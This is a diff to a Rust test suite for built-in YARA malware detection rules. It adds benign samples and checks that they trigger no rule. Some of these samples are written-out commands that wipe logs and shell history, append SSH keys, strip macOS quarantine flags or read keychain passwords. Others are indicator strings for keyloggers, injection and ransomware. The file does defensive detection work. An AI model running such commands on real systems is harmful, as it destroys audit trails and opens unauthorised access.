+            "socat TCP4-LIS^TEN:5555,fork EXEC:/bin/myscript",
+            "socat - EXEC:'ssh -l user server',pty,setsid,ctty",
+        ],
+    ),
+    neg(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &["perl -MI^O -e 'print \"hello\\n\"'"],
+    ),
+    // Linux_Webshell_PHP: Chromium locale pack, bluetoothd, vim's PHP
+    // completion list, Symfony Process.
     neg(
         "Linux_Webshell_PHP",
         Header::Text,
         &["do Windo^wsO teu", "InitLeProfi^lesManagerWithOp"],
     ),
-    // Linux_Log_Cleaner: lslogins.
+    neg(
+        ANY,
+        Header::Text,
+        &[
+            "let g:php_builtin_functions = {",
+            "\\ 'proc_op^en(': 'string cmd, array descriptorspec, array &pipes',",
+            "\\ 'sys^tem(': 'string command [, int &return_var]',",
+            "\\ 'pass^thru(': 'string command [, int &return_var]',",
+            "\\ 'preg_rep^lace(': 'mixed pattern, mixed replacement, mixed subject',",
+            "let s:php_superglobals = {'$_G^ET': '', '$_PO^ST': '', '$_REQ^UEST': ''}",
+        ],
+    ),
+    neg(
+        "Linux_Webshell_PHP",
+        Header::Text,
+        &[
+            "<?p^hp",
+            "$this->process = proc_op^en($commandline, $descriptors, $this->processPipes->pipes, $this->cwd);",
+        ],
+    ),
+    // Linux_Log_Cleaner: lslogins, appending to logs, image clean-up,
+    // utmpdump.
     neg(
         "Linux_Log_Cleaner",
         Header::Elf,
         &["/var/log/w^tmp", "/var/log/last^log", "/var/log/b^tmp", "trun^cate "],
+    ),
+    neg(
+        "Linux_Log_Cleaner",
+        Header::Text,
+        &[
+            "echo \"done\" >> /var/log/mess^ages",
+            "logger -t app started >> /var/log/sys^log",
+            "exec 2>/var/log/sec^ure",
+            "unset HIST^FILE",
+        ],
+    ),
+    neg(
+        "Linux_Log_Cleaner",
+        Header::Text,
+        &[
+            "rm -rf /var/l^og/*.gz",
+            "find /var/l^og -type f -exec truncate --size=0 {} \\;",
+            "history -c",
+            "rm -f /root/.bash_hist^ory",
+        ],
+    ),
+    neg(
+        "Linux_Log_Cleaner",
+        Header::Text,
+        &["utmp^dump /var/log/w^tmp > /tmp/wtmp.txt"],
+    ),
+    // Linux_Persistence_Cron: the crontab manual and a health-check entry.
+    neg(
+        "Linux_Persistence_Cron",
+        Header::Text,
+        &[
+            "# run five minutes after midnight, every day",
+            "5 0 * * *       $HOME/bin/daily.job >> $HOME/tmp/out 2>&1",
+            "/etc/cron^tab",
+            "@reboot echo hi",
+            "*/10 * * * * /usr/bin/cu^rl -fsS https://hc-ping.example/uuid > /dev/null",
+            "* * * * * /usr/local/bin/check",
+        ],
+    ),
+    // Linux_Persistence_SystemD: the systemd.service manual.
+    neg(
+        "Linux_Persistence_SystemD",
+        Header::Text,
+        &[
+            "ExecSt^art=/bin/sh -c 'dmesg | tac'",
+            "/etc/systemd/sys^tem/",
+            "[Serv^ice]",
+            "cu^rl ",
+            "PrivateTmp=yes",
+            "ExecSt^art=/usr/bin/foo /tmp/bar",
+        ],
+    ),
+    // Linux_SSH_Backdoor: the sshd manual and a Vagrant box provisioner.
+    neg(
+        "Linux_SSH_Backdoor",
+        Header::Text,
+        &[
+            ".Pa ~/.ssh/authorized_k^eys",
+            "An example authorized_keys file:",
+            "ssh-r^sa AAAAB3NzaC1yc2EAAAADAQABAAABAQDexampleexampleexampleexampleexampleexampleexample user@example.net",
+            "restrict,command=\"dump /home\" ssh-r^sa ...",
+            "PermitRoot^Login yes",
+            "/etc/ssh/sshd_con^fig",
+            "echo ",
+            ">> ",
+        ],
+    ),
+    neg(
+        "Linux_SSH_Backdoor",
+        Header::Text,
+        &[
+            "echo \"ssh-r^sa AAAAB3NzaC1yc2EAAAABIwAAAQEA6NF8iallvQVp22WDkTkyrtvp9eWW6A8YVr+kz4TjGYe7gHzIw vagrant\" >> /home/vagrant/.ssh/authorized_k^eys",
+            "sed -i 's/PasswordAuthentication no/PasswordAuthentication yes/' /etc/ssh/sshd_con^fig",
+        ],
+    ),
+    // Linux_Trojan_RotaJakiro: an X11 desktop client.
+    neg(
+        "Linux_Trojan_RotaJakiro",
+        Header::Elf,
+        &["/tmp/.X11-^unix/X%d", "/.config/auto^start/", "shm^get", "rot^ate"],
     ),
     // macOS_LaunchAgent_Persistence: git.
     neg(
@@ -405,7 +1145,24 @@ const NEGATIVES: &[Negative] = &[
             "bas^e64",
         ],
     ),
-    // macOS_Keychain_Theft: security(1), codesign, ldap tools, sc_auth.
+    // macOS_Shlayer_Adware and macOS_Gatekeeper_Bypass: an install script
+    // that installs into /usr/local/bin, a firmware tool.
+    neg(
+        ANY,
+        Header::Text,
+        &[
+            "curl -L -o /usr/local/bin/tool https://example.com/releases/download/v1/tool",
+            "chmod +^x /usr/local/bin/tool",
+            "xattr -d com.apple.quar^antine /usr/local/bin/tool",
+        ],
+    ),
+    neg(
+        "macOS_Shlayer_Adware",
+        Header::Text,
+        &["Flash the firmware", "hdiutil att^ach image.dmg"],
+    ),
+    // macOS_Keychain_Theft: security(1), codesign, ldap tools, sc_auth, the
+    // security manual, a CI script.
     neg(
         "macOS_Keychain_Theft",
         Header::MachO,
@@ -417,7 +1174,64 @@ const NEGATIVES: &[Negative] = &[
         ],
     ),
     neg("macOS_Keychain_Theft", Header::Text, &["security dump-key^chain"]),
-    // macOS_Dylib_Injection: launchctl, leaks, debugserver, TV.app.
+    neg(
+        "macOS_Keychain_Theft",
+        Header::Text,
+        &[
+            ".It Nm dump-key^chain",
+            "Comma-separated partition list. See output of \"security dump-key^chain\" for examples.",
+            "security find-generic-pass^word -a user -s service -w",
+            "-g",
+            "login.key^chain",
+        ],
+    ),
+    neg(
+        "macOS_Keychain_Theft",
+        Header::Text,
+        &[
+            "security unlock-key^chain -p \"$KEYCHAIN_PASSWORD\" ~/Library/Keychains/login.key^chain-db",
+            "TOKEN=$(security find-generic-pass^word -s deploy-token -w)",
+        ],
+    ),
+    // macOS_AppleScript_Dropper: cmake's cpack, a large native program,
+    // Homebrew's cask documentation, an admin prompt in a helper script.
+    neg(
+        "macOS_AppleScript_Dropper",
+        Header::MachO,
+        &["osascr^ipt", "/bin/sh", "base^64", "pass^word"],
+    ),
+    neg(
+        ANY,
+        Header::MachO,
+        &[
+            "osascr^ipt",
+            "cu^rl ",
+            "/bin/sh",
+            "base^64",
+            "/tmp/",
+            "pass^word",
+            "DYLD_INSERT_LI^BRARIES",
+            "DYLD_LIBRARY^_PATH",
+            "DYLD_FRAMEWORK^_PATH",
+            "dlo^pen",
+            "dl^sym",
+            "Swiz^zle",
+        ],
+    ),
+    neg(
+        "macOS_AppleScript_Dropper",
+        Header::Text,
+        &["osascr^ipt -e", "/bin/sh", "/tmp/", "pass^word", "System Prefe^rences"],
+    ),
+    neg(
+        "macOS_AppleScript_Dropper",
+        Header::Text,
+        &[
+            "osascr^ipt -e 'do shell scr^ipt \"launchctl kickstart -k system/com.example.helper\" with administrator privi^leges'",
+        ],
+    ),
+    // macOS_Dylib_Injection: launchctl, leaks, debugserver, TV.app, dyld's
+    // manual, the libgmalloc instructions.
     neg(
         "macOS_Dylib_Injection",
         Header::MachO,
@@ -440,13 +1254,91 @@ const NEGATIVES: &[Negative] = &[
             "objc_msg^Send",
         ],
     ),
-    // macOS_Gatekeeper_Bypass: Freeform TSUtility.
+    neg(
+        "macOS_Dylib_Injection",
+        Header::Text,
+        &[
+            "DYLD_FRAMEWORK^_PATH",
+            ".br",
+            "DYLD_LIBRARY^_PATH",
+            "DYLD_INSERT_LI^BRARIES",
+            "This is a colon separated list of additional dynamic libraries to load before the",
+            "dlo^pen",
+        ],
+    ),
+    neg(
+        "macOS_Dylib_Injection",
+        Header::Text,
+        &["DYLD_INSERT_LI^BRARIES=/usr/lib/libgmalloc.dylib ./app"],
+    ),
+    // macOS_Ransomware: an application using CommonCrypto with lock files,
+    // security software.
+    neg(
+        "macOS_Ransomware",
+        Header::MachO,
+        &[
+            "CommonCry^pto",
+            "CCCry^pt",
+            ".lo^cked",
+            "Desk^top",
+            "Docu^ments",
+            "NSFileMan^ager",
+        ],
+    ),
+    neg(
+        "macOS_Ransomware",
+        Header::MachO,
+        &["ran^som", ".encry^pted", "Desk^top", "Down^loads"],
+    ),
+    // macOS_Gatekeeper_Bypass: Freeform TSUtility, install instructions, a
+    // Sparkle-based updater.
     neg(
         "macOS_Gatekeeper_Bypass",
         Header::MachO,
         &["com.apple.quar^antine", "removex^attr"],
     ),
-    // Ransomware_File_Encryption_Pattern: file APIs alone, and no PE header.
+    neg(
+        "macOS_Gatekeeper_Bypass",
+        Header::Text,
+        &["xattr -d com.apple.quar^antine /Applications/Tool.app"],
+    ),
+    neg(
+        "macOS_Gatekeeper_Bypass",
+        Header::MachO,
+        &["com.apple.quar^antine", "removex^attr", "NST^ask", "/tmp/"],
+    ),
+    // macOS_Camera_Mic_Spy: a video-call application.
+    neg(
+        "macOS_Camera_Mic_Spy",
+        Header::MachO,
+        &[
+            "AVCaptureSes^sion",
+            "AVCaptureDe^vice",
+            "AVCaptureVideoData^Output",
+            "startRun^ning",
+            "addIn^put",
+            "NSURLSes^sion",
+            "uploadT^ask",
+        ],
+    ),
+    // macOS_MachO_Suspicious: podman-remote (Go syscall names, QEMU).
+    neg(
+        "macOS_MachO_Suspicious",
+        Header::MachO,
+        &["ptr^ace", "sys^ctl", "QE^MU", "VirtualB^ox"],
+    ),
+    // Ransomware_Generic_Strings: a Tor client, an encryption tool.
+    neg(
+        "Ransomware_Generic_Strings",
+        Header::Pe,
+        &[".on^ion", "CryptAcquireCon^text", "CryptGen^Key"],
+    ),
+    neg(
+        "Ransomware_Generic_Strings",
+        Header::Pe,
+        &["decrypt your fi^les", "CryptEn^crypt"],
+    ),
+    // Ransomware_File_Encryption_Pattern: file APIs alone, no PE header, CNG.
     neg(
         "Ransomware_File_Encryption_Pattern",
         Header::Pe,
@@ -461,14 +1353,102 @@ const NEGATIVES: &[Negative] = &[
     neg(
         "Ransomware_File_Encryption_Pattern",
         Header::Text,
-        &["CryptEn^crypt", "FindFirst^FileW", "FindNext^FileW", "Write^File"],
+        &[
+            "CryptEn^crypt",
+            "CryptGen^Key",
+            "FindFirst^FileW",
+            "FindNext^FileW",
+            "Write^File",
+            "MoveFile^ExW",
+            "GetLogical^Drives",
+        ],
     ),
-    // Worm_Email_Spreader: perlbug.
+    neg(
+        "Ransomware_File_Encryption_Pattern",
+        Header::Pe,
+        &[
+            "BCryptEn^crypt",
+            "BCryptGenerateSymmetric^Key",
+            "FindFirst^FileW",
+            "FindNext^FileW",
+            "Write^File",
+            "DeleteF^ileW",
+            "GetLogical^Drives",
+        ],
+    ),
+    // Trojan_*: a debugger, a GUI toolkit, an updater.
+    neg(
+        "Trojan_Process_Injection",
+        Header::Pe,
+        &[
+            "VirtualAll^ocEx",
+            "WriteProcess^Memory",
+            "OpenPro^cess",
+            "ReadProcess^Memory",
+        ],
+    ),
+    neg(
+        "Trojan_Keylogger_Indicators",
+        Header::Pe,
+        &["SetWindowsHo^okExW", "GetAsyncKey^State", "GetKey^State", "keyst^roke"],
+    ),
+    neg(
+        "Trojan_Downloader_Generic",
+        Header::Pe,
+        &["WinHttpSend^Request", "CreatePro^cessW", "%TE^MP%"],
+    ),
+    // Worm_*: cmake, a share browser, an autorun writer without copying,
+    // perlbug, a mail client that has contacts.
+    neg(
+        "Worm_Network_Propagation",
+        Header::MachO,
+        &["con^nect", "gethostby^name", "CopyFi^leW"],
+    ),
+    neg(
+        "Worm_Network_Propagation",
+        Header::Pe,
+        &["NetShare^Enum", "WNetAddConn^ection2W"],
+    ),
+    neg(
+        "Worm_USB_Propagation",
+        Header::Text,
+        &["autor^un.inf", "GetDriveT^ypeW"],
+    ),
     neg(
         "Worm_Email_Spreader",
         Header::Text,
         &["MAIL F^ROM:", "RCPT ^TO:", "Content-Disposition: atta^chment"],
     ),
+    neg(
+        "Worm_Email_Spreader",
+        Header::MachO,
+        &["MAIL F^ROM:", "RCPT ^TO:", "Cont^acts"],
+    ),
+    // PUA_*: macOS screen sharing and docker, a dictionary.
+    neg(
+        "PUA_Remote_Admin_Tool",
+        Header::MachO,
+        &["V^NC", "hid^den", "StartSer^vice"],
+    ),
+    neg(
+        "PUA_Remote_Admin_Tool",
+        Header::Elf,
+        &["v^nc", "stea^lth", "CreateSer^vice"],
+    ),
+    neg(
+        "PUA_Adware_Generic",
+        Header::Text,
+        &[
+            "adverti^sing",
+            "spons^ored",
+            "tool^bar",
+            "exten^sion",
+            "ho^ok",
+            "inj^ect",
+        ],
+    ),
+    // PECompact_Packed: "pec" inside ordinary words in a Windows launcher.
+    neg("PECompact_Packed", Header::Pe, &["inspe^ct", "spe^cified"]),
 ];
 
 fn builtin_yara_dir() -> PathBuf {
@@ -505,10 +1485,9 @@ fn matching_rules(rules: &yara_x::Rules, data: &[u8]) -> BTreeSet<String> {
 }
 
 fn part(s: &str) -> Vec<u8> {
-    if s == LONG_B64 {
-        return "QUJDREVGR0hJSktMTU5PUFFSU1RVVldYWVo0NTY3".repeat(8).into_bytes();
-    }
-    s.replace('^', "").into_bytes()
+    s.replace('^', "")
+        .replace(LONG_B64, &"QUJDREVGR0hJSktMTU5PUFFSU1RVVldYWVo0NTY3".repeat(8))
+        .into_bytes()
 }
 
 fn header_bytes(header: Header) -> Vec<u8> {
@@ -538,6 +1517,12 @@ fn header_bytes(header: Header) -> Vec<u8> {
             h.resize(32, 0);
             h
         }
+        Header::Fat => {
+            // Universal binary header (big endian), one architecture.
+            let mut h = vec![0xCA, 0xFE, 0xBA, 0xBE, 0, 0, 0, 1];
+            h.resize(32, 0);
+            h
+        }
     }
 }
 
@@ -552,7 +1537,7 @@ fn build(header: Header, parts: &[&str]) -> Vec<u8> {
 }
 
 #[test]
-fn repaired_rules_match_their_samples() {
+fn builtin_rules_match_their_samples() {
     let rules = builtin_rules();
     let mut failures = Vec::new();
     for case in POSITIVES {
@@ -565,7 +1550,7 @@ fn repaired_rules_match_their_samples() {
 }
 
 #[test]
-fn repaired_rules_need_the_whole_combination() {
+fn builtin_rules_need_the_whole_combination() {
     let rules = builtin_rules();
     let mut failures = Vec::new();
     for case in POSITIVES.iter().filter(|c| c.singles) {
@@ -580,16 +1565,34 @@ fn repaired_rules_need_the_whole_combination() {
 }
 
 #[test]
-fn repaired_rules_skip_system_binary_shapes() {
+fn builtin_rules_skip_benign_shapes() {
     let rules = builtin_rules();
     let mut failures = Vec::new();
     for case in NEGATIVES {
         let hits = matching_rules(&rules, &build(case.header, case.parts));
-        if hits.contains(case.rule) {
-            failures.push(format!("{} matched {:?}", case.rule, case.parts));
+        let hit = if case.rule == ANY {
+            !hits.is_empty()
+        } else {
+            hits.contains(case.rule)
+        };
+        if hit {
+            failures.push(format!("{} matched {:?} (all hits: {hits:?})", case.rule, case.parts));
         }
     }
     assert!(failures.is_empty(), "{}", failures.join("\n"));
+}
+
+#[test]
+fn every_positive_rule_exists() {
+    let rules = builtin_rules();
+    let names: BTreeSet<String> = rules.iter().map(|r| r.identifier().to_string()).collect();
+    let missing: Vec<&str> = POSITIVES
+        .iter()
+        .map(|c| c.rule)
+        .chain(NEGATIVES.iter().map(|c| c.rule).filter(|r| *r != ANY))
+        .filter(|r| !names.contains(*r))
+        .collect();
+    assert!(missing.is_empty(), "samples name unknown rules: {missing:?}");
 }
 
 #[test]
@@ -602,12 +1605,13 @@ written to check that ordinary prose does not trigger any detection rule at all.
 cp README.md build/\ngrep -n TODO src/*.c | wc -l\necho \"done\"\nexit 0\n"
         .to_vec();
     let json = br#"{"name": "example", "version": "1.2.3", "tags": ["a", "b"], "enabled": true}"#.to_vec();
-    let buffers: [(&str, Vec<u8>); 6] = [
+    let buffers: [(&str, Vec<u8>); 7] = [
         ("english text", english),
         ("shell script", script),
         ("ELF header", header_bytes(Header::Elf)),
         ("PE header", header_bytes(Header::Pe)),
         ("Mach-O header", header_bytes(Header::MachO)),
+        ("fat Mach-O header", header_bytes(Header::Fat)),
         ("JSON document", json),
     ];
     let mut failures = Vec::new();
